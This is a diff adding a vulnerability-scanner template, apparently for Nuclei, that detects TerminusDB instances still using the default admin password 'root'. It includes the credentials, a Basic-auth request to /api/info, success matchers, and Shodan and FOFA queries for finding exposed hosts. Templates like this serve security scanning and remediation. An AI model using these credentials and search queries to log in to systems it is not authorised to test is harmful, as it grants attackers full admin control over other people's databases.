@@ -1,0 +1,53 @@
+id: terminusdb-default-login
+
+info:
+  name: TerminusDB - Default Login
+  author: s4e-io
+  severity: high
+  description: |
+    TerminusDB contains a default login caused by the official Docker entrypoint initialising the store with the admin password root when TERMINUSDB_ADMIN_PASS is not set, letting remote attackers sign in as admin and read, change or delete every database, schema, user and organization.
+  reference:
+    - https://github.com/terminusdb/terminusdb/blob/v11.1.17/distribution/init_docker.sh
+    - https://github.com/terminusdb/terminusdb/blob/main/GETTING_STARTED.md
+    - https://github.com/terminusdb/terminusdb-docs/blob/main/terminusdb/install/install-as-docker-container.md
+  classification:
+    cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:L/A:L
+    cvss-score: 8.3
+    cwe-id: CWE-522
+  metadata:
+    verified: true
+    max-request: 1
+    vendor: terminusdb
+    product: terminusdb
+    shodan-query: 'http.html:"@terminusdb"'
+    fofa-query: 'body="@terminusdb"'
+  tags: terminusdb,default-login
+
+variables:
+  username: "admin"
+  password: "root"
+
+http:
+  - raw:
+      - |
+        GET /api/info HTTP/1.1
+        Host: {{Hostname}}
+        Authorization: Basic {{base64(username + ':' + password)}}
+
+    host-redirects: true
+    max-redirects: 2
+
+    matchers:
+      - type: dsl
+        dsl:
+          - 'contains_all(body, "api:InfoResponse", "terminusdb://system/data/User/admin", "api:success")'
+          - 'contains(content_type, "json")'
+          - 'status_code == 200'
+        condition: and
+
+    extractors:
+      - type: json
+        name: version
+        json:
+          - '.["api:info"].terminusdb.version'
+# digest: 4a0a00473045022100e66ae1d7898c5e4f6ab5c01d182ec47857f22503f9da5a5a30acf4192303d149022062a03d80fafe6e4e1efb54cf4c8374bbe4575cc8b283237098c29a0d7e7f0e97:922c64590222798bb761d5b6d8e72950
